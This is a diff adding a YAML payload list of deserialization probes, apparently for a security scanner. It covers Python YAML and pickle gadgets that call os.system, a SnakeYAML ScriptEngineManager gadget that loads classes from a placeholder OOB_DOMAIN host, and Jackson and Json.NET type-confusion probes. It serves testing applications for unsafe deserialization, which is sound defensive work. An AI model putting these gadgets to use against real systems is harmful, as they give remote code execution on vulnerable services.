@@ -1,0 +1,41 @@
+surface: deser
+version: 1
+entries:
+  - id: deser-java-urldns
+    payload: "JAVA_SERIALIZED_URLDNS_OOB"
+    context: body
+    tags: [java, oob, safe-gadget]
+    risk: oob
+    notes: Generate with ysoserial URLDNS for the OOB domain; this is a DNS-only gadget.
+  - id: deser-yaml-python-apply
+    payload: "!!python/object/apply:os.system ['echo MARKER']"
+    context: yaml
+    tags: [yaml, python]
+    risk: destructive
+    expected: MARKER
+  - id: deser-yaml-java-scriptengine
+    payload: "!!javax.script.ScriptEngineManager [!!java.net.URLClassLoader [[!!java.net.URL ['http://OOB_DOMAIN/']]]]"
+    context: yaml
+    tags: [yaml, java, oob]
+    risk: oob
+  - id: deser-python-reduce
+    payload: "cos\nsystem\n(S'echo MARKER'\ntR."
+    context: pickle
+    tags: [python, pickle]
+    risk: destructive
+    expected: MARKER
+  - id: deser-php-wakeup
+    payload: 'O:8:"stdClass":0:{}'
+    context: php
+    tags: [php]
+    risk: read
+  - id: deser-json-type
+    payload: '{"@type":"java.lang.Runtime","@class":"java.lang.Runtime"}'
+    context: json
+    tags: [jackson, java]
+    risk: destructive
+  - id: deser-dotnet-typename
+    payload: '{"$type":"System.Windows.Data.ObjectDataProvider, PresentationFramework"}'
+    context: json
+    tags: [dotnet, json.net]
+    risk: destructive
